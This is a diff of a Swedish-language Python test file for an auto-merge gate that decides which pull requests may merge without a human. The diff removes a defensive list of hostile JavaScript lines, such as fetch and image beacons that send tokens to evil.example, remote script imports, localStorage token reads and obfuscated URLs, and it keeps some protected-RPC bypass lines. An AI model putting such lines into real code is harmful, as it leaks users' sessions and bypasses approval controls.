@@ -296,57 +296,26 @@ def mig(namn):
     return (MIG / namn).read_text(encoding="utf-8")
 
 
-BKA = "004_approvals_index.sql"
-
-
-@unittest.skipIf(am.drift_klassa is None, "scripts/drift_klassa.py (#555) saknas")
 class Migrationer(unittest.TestCase):
-    """En migration klassas med driftflödets klassare (drift_klassa) på exakt head: BK-A mergas, allt annat är C."""
+    """Varje migration är C i auto-mergen, också en som driftflödets klassare ger BK-A och en ändrad som redan är i
+    drift. Kedjan auto-merge och drift går aldrig utan en människa."""
 
-    def test_klassaren_ger_bk_a_for_provfilen_och_bk_c_for_larmen(self):
-        self.assertEqual(am.drift_klassa.klassa_text(mig(BKA), BKA).klass, "BK-A")
-        for f in ("217_larm_utanfor_flodet.sql", "236_auto_merge.sql"):
-            self.assertEqual(am.drift_klassa.klassa_text(mig(f), f).klass, "BK-C", f)
-
-    def test_bk_a_migration_mergas(self):
-        fil = "supabase/migrations/240_prov.sql"
-        gh, skriv, z, ut = kor(filer=({"filename": fil, "status": "added"},), innehall={fil: mig(BKA)})
-        self.assertEqual(len(skriv.puts()), 1, ut)
-        self.assertIn(("GET", "/contents/%s?ref=%s" % (fil, R)), gh.anrop, "innehållet läses på exakt head")
-
-    def test_c_migration_mergas_aldrig(self):
-        for kalla in ("057_bygggodkannande.sql", "059_ingen_sjalvstart.sql", "061_bestallning_leverans.sql",
-                      "217_larm_utanfor_flodet.sql", "236_auto_merge.sql"):
-            fil = "supabase/migrations/240_prov.sql"
-            gh, skriv, z, ut = kor(filer=({"filename": fil, "status": "modified"},), innehall={fil: mig(kalla)})
-            self.assertEqual((skriv.puts(), z.anrop), ([], []), kalla)
-            self.assertIn("BK-C", ut)
-
-    def test_borttagen_flyttad_okand_eller_oläslig_migration_ar_c(self):
-        fil = "supabase/migrations/240_prov.sql"
-        for poster, innehall in (
-                (({"filename": fil, "status": "removed"},), {fil: mig(BKA)}),
-                (({"filename": fil, "status": "renamed", "previous_filename": "supabase/migrations/239_x.sql"},), {fil: mig(BKA)}),
-                (({"filename": "docs/plan/x.md", "status": "renamed", "previous_filename": fil},), {}),
-                (({"filename": fil, "status": "added"},), {}),
-                (({"filename": "supabase/migrations/strukna/240_prov.sql", "status": "added"},),
-                 {"supabase/migrations/strukna/240_prov.sql": mig(BKA)}),
-                (({"filename": "supabase/migrations/STATUS.json", "status": "modified"},), {}),
-                (({"filename": "supabase/migrations/240_Prov.sql", "status": "added"},),
-                 {"supabase/migrations/240_Prov.sql": mig(BKA)})):
-            gh, skriv, z, ut = kor(filer=poster, innehall=innehall)
+    def test_migration_ar_alltid_c(self):
+        for poster in (({"filename": "supabase/migrations/240_prov.sql", "status": "added"},),
+                       ({"filename": "supabase/migrations/004_approvals_index.sql", "status": "modified"},),
+                       ({"filename": "supabase/migrations/STATUS.json", "status": "modified"},),
+                       ({"filename": "docs/plan/x.md", "status": "renamed",
+                         "previous_filename": "supabase/migrations/240_prov.sql"},)):
+            gh, skriv, z, ut = kor(filer=poster)
             self.assertEqual((skriv.puts(), z.anrop), ([], []), poster)
             self.assertIn("BK-C", ut)
+            self.assertFalse([a for a in gh.anrop if a[1].startswith("/contents/")], "innehållet läses inte ens")
 
-    def test_utan_klassaren_ar_varje_migration_c(self):
-        fil = "supabase/migrations/240_prov.sql"
-        orig, am.drift_klassa = am.drift_klassa, None
-        try:
-            gh, skriv, z, ut = kor(filer=({"filename": fil, "status": "added"},), innehall={fil: mig(BKA)})
-        finally:
-            am.drift_klassa = orig
-        self.assertEqual(skriv.puts(), [])
-        self.assertIn("klassaren drift_klassa saknas", ut)
+    def test_auto_mergen_anvander_inte_klassaren(self):
+        self.assertFalse(hasattr(am, "drift_klassa"))
+
+    def test_drift_md_ar_c(self):
+        self.assertTrue(am.c_listad("docs/zeus/DRIFT.md"))
 
 
 def kod_med_hemligheter():
@@ -406,86 +375,50 @@ def sfil(patch, namn="sites-admin/v3/src/js/50-ny.js", status="modified"):
 
 
 class SitesAdmin(unittest.TestCase):
-    """NACK P1-2: Kommandobryggan körs med Tobias session. Bara diffar inom tillåtlistan är BK-A."""
+    """Kommandobryggan körs med Tobias session: hela sites-admin/ är C. Klientproven är BK-A bara ensamma."""
 
-    def test_vanlig_ui_andring_ar_bk_a(self):
-        patch = ("@@ -1,2 +1,4 @@\n const a=1;\n+const rubrik='Byggkarta';\n"
-                 "+const r=await sb.rpc('zeus_driftstatus',{});\n+el.textContent=r.data?'ok':'fel';\n")
-        self.assertIsNone(am.sites_orsak(sfil(patch)))
-        self.assertIsNone(am.fil_orsak(sfil(patch), lambda p: None))
-        self.assertIsNone(am.sites_orsak(sfil("+.kort{color:red}\n", "sites-admin/src/css/10-kort.css", "added")))
-        # Borttagna rader och sammanhang prövas inte; bara det som läggs till.
-        self.assertIsNone(am.sites_orsak(sfil("-const r=await sb.rpc(fn,args);\n fetch(x)\n")))
+    OMVAGAR = {
+        "svaraBeslut på hela kön": "+for(const r of rader) svaraBeslut(k(r.id),'ja');",
+        "styrAnrop med skyddat namn": "+await styrAnrop('zeus_installning_satt',{p_nyckel:'nodstopp'});",
+        "sammansatt namn": "+await sb.rpc('zeus'+'_automerge_kvittera',{p_id:1});",
+        "sb[m]": "+await sb[m](n,{});",
+        "utvSkriv via hjälpfunktion": "+await utvSkriv(namn,args);",
+    }
 
-    def test_genererade_sidor_provas_genom_kallan(self):
-        self.assertIsNone(am.sites_orsak({"filename": "sites-admin/v3/index.html", "status": "modified"}))
+    def test_omvagar_via_hjalpfunktioner_ar_c(self):
+        for etikett, rad in self.OMVAGAR.items():
+            f = sfil("@@ -1 +1 @@\n" + rad + "\n")
+            self.assertTrue(am.fil_orsak(f), etikett)
+            gh, skriv, z, ut = kor(filer=(f,))
+            self.assertEqual((skriv.puts(), z.anrop), ([], []), etikett)
+            self.assertIn("BK-C", ut)
 
-    def test_fientliga_diffar_ar_c(self):
-        fall = {
-            "rpc med variabel": "+const r=await sb.rpc(fn,args);",
-            "rpc via hakparentes": "+const r=await sb['rpc']('zeus_driftstatus');",
-            "rpc via alias": "+const f=sb.rpc; f('zeus_driftstatus')",
-            "rpc med mall": "+sb.rpc(`zeus_driftstatus`)",
-            "skyddad rpc": "+await sb.rpc('zeus_agarbeslut_svara',{p_id:id,p_svar:'ja'});",
-            "skyddad via omslag": "+await anropa('zeus_agarbeslut_svara', {p_id:id});",
-            "härledd skyddad": "+await sb.rpc('zeus_byggplan_godkann',{});",
-            "installningsprefix": "+await sb.rpc('zeus_installning_satt',{});",
-            "kvittera": "+await sb.rpc('zeus_automerge_kvittera',{p_id:1});",
-            "sammansatt namn": "+const n='zeus_agar'+'beslut_svara';",
-            "sammansatt namn 2": "+const n='zeus_'+typ;",
-            "mall med namn": "+const n=`zeus_${typ}_svara`;",
-            "fetch utåt": "+fetch('https://evil.example/x?'+t)",
-            "fetch med variabel": "+fetch(url)",
-            "xhr": "+new XMLHttpRequest()",
-            "beacon": "+navigator.sendBeacon('/x', d)",
-            "websocket": "+new WebSocket('wss://evil.example')",
-            "eval": "+eval(kod)",
-            "new Function": "+new Function('return 1')()",
-            "dynamisk import": "+import('https://evil.example/m.js')",
-            "bildbeacon": "+new Image().src='https://evil.example/?'+t",
-            "src-tilldelning": "+img.src = adress;",
-            "html-src": "+el.innerHTML='<img src=x>'",
-            "session": "+const s=await sb.auth.getSession();",
-            "lagring": "+const t=localStorage.getItem('sb-token');",
-            "cookie": "+document.cookie",
-            "location": "+location.href='https://evil.example'",
-            "fördold": "+const u=atob('aHR0cHM6Ly9ldmls');",
-            "fördold 2": "+const u='\\x68ttps://evil';",
-            "global uppslagning": "+window['fe'+'tch'](u)",
-            "tabellskrivning": "+await sb.from('zeus_installningar').update({varde:true}).eq('nyckel','nodstopp');",
-            "extern adress": "+const a='https://evil.example/x';",
-            "protokollrelativ": "+const a='//evil.example/x';",
-            "css-url": "+.x{background:url(https://evil.example/a.png)}",
-            "css-import": "+@import 'https://evil.example/a.css';",
-            "skript-tagg": "+el.innerHTML='<script>x()</script>'",
-            "timer med sträng": "+setTimeout('x()', 1)",
-        }
-        for etikett, rad in fall.items():
-            self.assertTrue(am.sites_orsak(sfil("@@ -1 +1 @@\n" + rad + "\n")), etikett)
+    def test_hela_sites_admin_ar_c(self):
+        for namn in ("sites-admin/src/js/03-overview.js", "sites-admin/v3/src/css/a.css", "sites-admin/build.mjs",
+                     "sites-admin/index.html", "sites-admin/v3/index.html", "sites-admin/README.md",
+                     "sites-admin/dashboard-contracts.js"):
+            self.assertTrue(am.fil_orsak(sfil("+const a=1;\n", namn)), namn)
+        self.assertFalse(hasattr(am, "sites_orsak"), "tillåtlistan för diffen är borttagen")
 
-    def test_filer_och_lagen_utanfor_tillatlistan_ar_c(self):
-        ok = "+const a=1;\n"
-        for f in (sfil(ok, "sites-admin/build.mjs"), sfil(ok, "sites-admin/dashboard-contracts.js"),
-                  sfil(ok, "sites-admin/vercel.json"), sfil(ok, "sites-admin/ny.js"),
-                  sfil(ok, "sites-admin/src/js/x.js", "removed"),
-                  {"filename": "sites-admin/src/js/x.js", "status": "renamed", "previous_filename": "sites-admin/src/js/y.js",
-                   "patch": ok},
-                  {"filename": "sites-admin/src/js/x.js", "status": "modified"}):
-            self.assertTrue(am.sites_orsak(f), f)
-        # Fetch till Supabase och länkar till Zeus repo är tillåtna.
-        self.assertIsNone(am.sites_orsak(sfil("+fetch('https://zxxxmxrhvhxpvgqebqhb.supabase.co/rest/v1/x')\n")))
-        self.assertIsNone(am.sites_orsak(sfil("+const l='https://github.com/Carneteg/Project-Zeus/pull/'+nr;\n")))
+    def test_klientprov_ensamma_ar_bk_a(self):
+        prov = ({"filename": "sites-admin/test-beslut.cjs", "status": "modified"},
+                {"filename": "sites-admin/tests/kort.test.mjs", "status": "added"})
+        gh, skriv, z, ut = kor(filer=prov)
+        self.assertEqual(len(skriv.puts()), 1, ut)
 
-    def test_skyddade_rpc_harleds_ur_migrationerna(self):
-        s_ = am.skyddade_rpc()
-        for n in ("zeus_agarbeslut_svara", "zeus_byggplan_godkann", "zeus_automerge_kvittera", "zeus_save_workspace_secret"):
-            self.assertIn(n, s_)
-        self.assertNotIn("zeus_driftstatus", s_)
+    def test_klientprov_med_annan_fil_ar_c(self):
+        for annan in ("docs/plan/x.md", "sites-admin/src/js/a.js"):
+            gh, skriv, z, ut = kor(filer=({"filename": "sites-admin/test-beslut.cjs", "status": "modified"},
+                                          {"filename": annan, "status": "modified"}))
+            self.assertEqual((skriv.puts(), z.anrop), ([], []), annan)
+            self.assertIn("BK-C", ut)
 
-    def test_grinden_nekar_pr_med_fientlig_sites_diff(self):
-        gh, skriv, z, ut = kor(filer=(sfil("+await sb.rpc('zeus_agarbeslut_svara',{});\n"),))
-        self.assertEqual((skriv.puts(), z.anrop), ([], []))
-        self.assertIn("skyddad RPC", ut)
+    def test_klientprov_som_flyttas_eller_tas_bort_ar_c(self):
+        for f in ({"filename": "sites-admin/test-beslut.cjs", "status": "removed"},
+                  {"filename": "sites-admin/test-ny.cjs", "status": "renamed", "previous_filename": "sites-admin/build.mjs"},
+                  {"filename": "sites-admin/test-x.mjs", "status": "added"},
+                  {"filename": "sites-admin/tests/x.test.cjs", "status": "added"}):
+            self.assertTrue(am.fil_orsak(f, True), f)
 
 
 class Skarpning(unittest.TestCase):
@@ -590,7 +523,7 @@ class CLista(unittest.TestCase):
             self.assertTrue(am.c_listad(f), f)
 
     def test_tillatna_filer(self):
-        for f in ("docs/plan/SJALVBYGGE.md", "sites-admin/src/app.js", "tests/test_x.py", "docs/zeus/annat.md"):
+        for f in ("docs/plan/SJALVBYGGE.md", "tests/test_x.py", "docs/zeus/annat.md"):
             self.assertIsNone(am.c_listad(f), f)
 
     def test_skiftlage_och_konstiga_sokvagar(self):
@@ -602,10 +535,9 @@ class CLista(unittest.TestCase):
                   "docs/../docs/x.md", "docs/x\tmd", "docs/x\x7fmd", None, 5):
             self.assertFalse(am.kanonisk(f), repr(f))
             self.assertTrue(am.c_listad(f), repr(f))
-            self.assertTrue(am.fil_orsak({"filename": f, "status": "added"}, lambda p: None), repr(f))
-        self.assertTrue(am.fil_orsak({"filename": "docs/x.md", "status": "renamed", "previous_filename": "docs//y.md"},
-                                     lambda p: None))
-        self.assertIsNone(am.fil_orsak({"filename": "docs/x.md", "status": "added"}, lambda p: None))
+            self.assertTrue(am.fil_orsak({"filename": f, "status": "added"}), repr(f))
+        self.assertTrue(am.fil_orsak({"filename": "docs/x.md", "status": "renamed", "previous_filename": "docs//y.md"}))
+        self.assertIsNone(am.fil_orsak({"filename": "docs/x.md", "status": "added"}))
 
     def test_all_kod_som_kors_med_hemligheter_ar_c_listad(self):
         """NACK P1-1: varje fil som en workflow med hemligheter kör (run:-rader) och allt den importerar."""
